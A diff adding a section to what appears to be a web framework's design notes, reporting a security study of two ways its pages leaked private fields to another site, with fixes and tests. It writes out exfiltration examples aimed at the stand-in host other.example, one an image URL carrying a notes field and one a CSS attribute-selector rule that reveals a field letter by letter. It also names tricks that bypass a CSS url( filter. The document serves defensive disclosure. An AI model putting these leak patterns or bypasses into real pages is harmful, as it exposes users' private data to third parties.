@@ -1029,3 +1029,26 @@ A passing suite written by the author carried no information about these guarant
 ## Next experiment
 
 Make "must be decided" one rule in the type checker for `outbound.Outcome`. Replay the six inputs under `bench/escapes/outcome` and `bench/escapes/result`. Count the tour inputs that the same rule would reject for `Result`. That number decides between a flow analysis for `T004` and a smaller promise.
+
+## Two leaks from a page
+
+A study of the security of Aiv asked on 27 December 2026 what a program that nobody reads can do with a private field. In two programs a page sent one to another site although nobody had pressed anything. The study saw both in a browser with the Kit of `a56cc34a`. No test had asked where the browser of a person sends something.
+
+| Id | What was accepted | Pattern | State |
+|---|---|---|---|
+| B1 | An image whose address holds a private field, as `html.url("https://other.example/p.png?n=" <> notes)` in `html.img` | Wrong model | Fixed |
+| B2 | A stylesheet of the project with a rule for each beginning of a field, as `input[value^="B"] { background: url("https://other.example/B.png") }` | Yes without looking | Fixed |
+
+**What the program did.** It wrote a value into a page that this person was allowed to read. No permission was missing, and no effect: a view that puts a text into an address does the same as one that puts it into a paragraph.
+
+**Who learned what.** The site in the address got the notes of a task as soon as their owner opened the page. With the stylesheet it learned how the text of a field begins, also that of a hidden one, and more rules tell more letters. Whoever writes the program chooses the site.
+
+**Why nothing stopped it.** The policy of the host said that images come from anywhere, because it took an image for something that a page shows. A browser also asks for it, and the question goes out with its address. The check of a stylesheet left out every address with a scheme, because it was there to find files that are missing.
+
+**What stops it now.** The policy of each page allows images of its own site and of those that the contract of the pages lists in `img`. The policy is what stops an image, also one whose address comes from data. Where the contract lists a site, the policy allows it to a stylesheet as well, so there the Kit is the only one that stops a rule. It refuses every address in a stylesheet that is no file of `static`. `aivk check` refuses an image of another site in the source, and `aivk judge` and `aivk walk` name one that comes from data in the pages that they compute. These commands find such an image early. None of them can stop one whose address comes from data. A page that `aivk build` writes as a file has no policy, so the build looks at each page that it writes and refuses an image of a site that is not in the list.
+
+**The first reader of stylesheets was easy to pass.** It looked for the letters `url(`, so `\75rl(`, `image-set("...")` and an `@import` behind a comment went by, and a quote in the wrong place hid the rest of the file. The new one splits a file into the tokens of CSS. We mixed 16,000 stylesheets from such pieces and opened them in the browser of the tests. It asked for 5,704 addresses. The new reader had found each of them, and the old one had missed 3,837. The scripts of this comparison are not in the tree. The reader refuses what it cannot tell, such as `image-set(var(--a) 1x)` or a text in a function that it does not know. Of 293 stylesheets of public packages one had something of that kind.
+
+**The test.** `just page-check` opens a page of a real site, with a second listener as the other site. With the Kit of `bed84f5d`, which still calls itself 0.3.0-dev.40, the image and the rule of a stylesheet reach it, and now neither does. The Kit refuses such a rule in a file, so the test puts it into the open page. The refusal has its own test in `tools/cli/tests/pages.rs`. The image of a listed site is shown.
+
+**What is still open.** A site in the list learns whatever stands in the address of an image, and the contract cannot say which fields may stand there. A link takes its address along when somebody presses it. Some browsers look up the name of the site in a link before somebody presses it, and a program can write data into that name. The host asks them not to, with `X-DNS-Prefetch-Control`, and nobody has tried in a browser whether they obey.
